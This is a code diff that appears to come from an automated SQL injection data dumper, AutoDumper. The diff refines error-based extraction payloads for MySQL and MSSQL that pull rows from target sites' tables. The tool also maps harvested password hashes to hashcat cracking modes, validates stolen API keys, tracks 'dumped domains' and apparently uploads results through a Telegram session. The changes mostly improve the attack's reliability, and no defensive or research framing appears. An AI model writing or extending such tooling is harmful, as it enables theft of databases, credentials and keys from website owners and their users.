@@ -36,6 +36,9 @@ from dataclasses import dataclass, field
 from pathlib import Path
 from loguru import logger
 
+# H-fix: SQL identifier validation — prevent second-order injection
+_SAFE_SQL_IDENT = re.compile(r'^[a-zA-Z0-9_]{1,128}$')
+
 
 # ──────────────────────────────────────────────────────────────────
 # Data classes
@@ -90,7 +93,7 @@ HASH_PATTERNS = [
     (re.compile(r'^\$1\$[A-Za-z0-9./]{8}\$[A-Za-z0-9./]{22}$'), "md5crypt", 128, "hashcat -m 500"),
     (re.compile(r'^\$5\$[A-Za-z0-9./]+\$[A-Za-z0-9./]{43}$'), "sha256crypt", 256, "hashcat -m 7400"),
     (re.compile(r'^\$6\$[A-Za-z0-9./]+\$[A-Za-z0-9./]{86}$'), "sha512crypt", 512, "hashcat -m 1800"),
-    (re.compile(r'^[a-f0-9]{32}$'), "MD5", 128, "hashcat -m 0"),
+    (re.compile(r'^[a-f0-9]{32}$'), "MD5 / NTLM", 128, "hashcat -m 0 (MD5) or -m 1000 (NTLM)"),
     (re.compile(r'^[a-f0-9]{40}$'), "SHA1", 160, "hashcat -m 100"),
     (re.compile(r'^[a-f0-9]{64}$'), "SHA256", 256, "hashcat -m 1400"),
     (re.compile(r'^[a-f0-9]{128}$'), "SHA512", 512, "hashcat -m 1700"),
@@ -108,8 +111,7 @@ HASH_PATTERNS = [
     (re.compile(r'^\$argon2(?:i|d|id)\$v=\d+\$m=\d+,t=\d+,p=\d+\$[A-Za-z0-9+/]+=*\$[A-Za-z0-9+/]+=*$'), "Argon2", 256, "hashcat -m 13000"),
     # scrypt
     (re.compile(r'^\$s0\$[a-f0-9]+\$[A-Za-z0-9+/]+=*\$[A-Za-z0-9+/]+=*$'), "scrypt", 256, "hashcat -m 8900"),
-    # NTLM
-    (re.compile(r'^[a-f0-9]{32}$'), "NTLM (possible)", 128, "hashcat -m 1000"),
+    # Note: MD5 / NTLM ambiguity handled in the MD5 entry above
     # Cisco
     (re.compile(r'^(?:\$9\$|JDlRWQ)[A-Za-z0-9./+]{14,}'), "Cisco Type 9 (scrypt)", 256, "hashcat -m 9300"),
     (re.compile(r'^\$8\$[A-Za-z0-9./]{14}\$[A-Za-z0-9./]{43}$'), "Cisco Type 8 (PBKDF2)", 256, "hashcat -m 9200"),
@@ -1218,8 +1220,7 @@ class AutoDumper:
             # v7.2: Track partial dumps for potential requeue
             # If we got very few rows, the server may have timed out mid-extraction
             if parsed.total_rows > 0 and parsed.total_rows < 20:
-                _url_entry = self._partial_dumps.get(_url_key, {})
-                _retries = _url_entry.get("retries", 0)
+                _retries = self._partial_dumps.get(_url_key, {}).get("retries", 0)
                 if _retries < 2:  # Max 2 requeue attempts
                     self._partial_dumps[_url_key] = {
                         "offset": parsed.total_rows,
@@ -1231,6 +1232,8 @@ class AutoDumper:
         except Exception as e:
             logger.debug(f"adding to dumped domains: {e}")
         
+        # M-fix: Close telegram upload session (prevent ResourceWarning)
+        await self.close_telegram_session()
         return parsed
 
     def get_partial_dump_urls(self) -> list:
@@ -1688,8 +1691,9 @@ class AutoDumper:
         mapping: dict[str, str] = {}
         for line in raw.strip().splitlines():
             line = line.strip()
-            if line.startswith(('-', '•')):
-                line = line[1:].strip()
+            while line and line[0] in '-•':
+                line = line[1:]
+            line = line.strip()
             if ":" in line:
                 parts = line.split(":", 1)
                 col_name = parts[0].strip()
@@ -1953,13 +1957,13 @@ class AutoDumper:
                 seen = set()
                 unique_keys = []
                 for k in keys_to_validate:
-                    key_hash = hashlib.md5(k.raw_key.encode()).hexdigest()
+                    key_hash = hashlib.md5(k["value"].encode()).hexdigest()
                     if key_hash not in seen:
                         seen.add(key_hash)
                         unique_keys.append(k)
                 
-                batch = await self.key_validator.validate_and_report(
-                    unique_keys, url, session,
+                batch = await self.key_validator.validate_batch(
+                    unique_keys, source_url=url,
                 )
                 if batch:
                     for v in batch.results:
@@ -2158,6 +2162,15 @@ class AutoDumper:
         if not columns:
             return []
         
+        # H-fix: Validate SQL identifiers to prevent second-order injection
+        if not _SAFE_SQL_IDENT.match(table):
+            logger.warning(f"[DIOS] Rejecting unsafe table name: {table!r}")
+            return []
+        columns = [c for c in columns if _SAFE_SQL_IDENT.match(c)]
+        if not columns:
+            logger.warning(f"[DIOS] No safe column names for table {table}")
+            return []
+
         parsed_url = urlparse(url)
         base_params = parse_qs(parsed_url.query, keep_blank_values=True)
         
@@ -2173,7 +2186,8 @@ class AutoDumper:
                 payload = f"' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT GROUP_CONCAT({cols_concat} SEPARATOR 0x0a) FROM {table} LIMIT 20),0x7e))-- -"
         elif dbms == "mssql":
             cols_concat_mssql = "+','+".join(f"ISNULL(CAST({c} AS VARCHAR(MAX)),'')" for c in columns[:10])
-            payload = f"' AND 1=CONVERT(int,(SELECT TOP 1 {cols_concat_mssql} FROM {table}))-- -"
+            # Wrap in ~ markers so tilde_match extraction works for MSSQL too
+            payload = f"' AND 1=CONVERT(int,'~'+(SELECT TOP 1 {cols_concat_mssql} FROM {table})+'~')-- -"
         else:
             return []
         
@@ -2195,6 +2209,14 @@ class AutoDumper:
             
             # Extract data between ~ markers
             tilde_match = re.search(r'~([^~]{3,5000})~', body)
+            if not tilde_match and dbms == "mssql":
+                # MSSQL CONVERT error: "...converting the nvarchar value 'DATA' to data type int"
+                convert_match = re.search(
+                    r"converting\s+(?:the\s+)?(?:n?varchar|ntext)\s+value\s+'([^']{3,5000})'",
+                    body, re.I,
+                )
+                if convert_match:
+                    tilde_match = convert_match
             if tilde_match:
                 raw = tilde_match.group(1)
                 rows = []
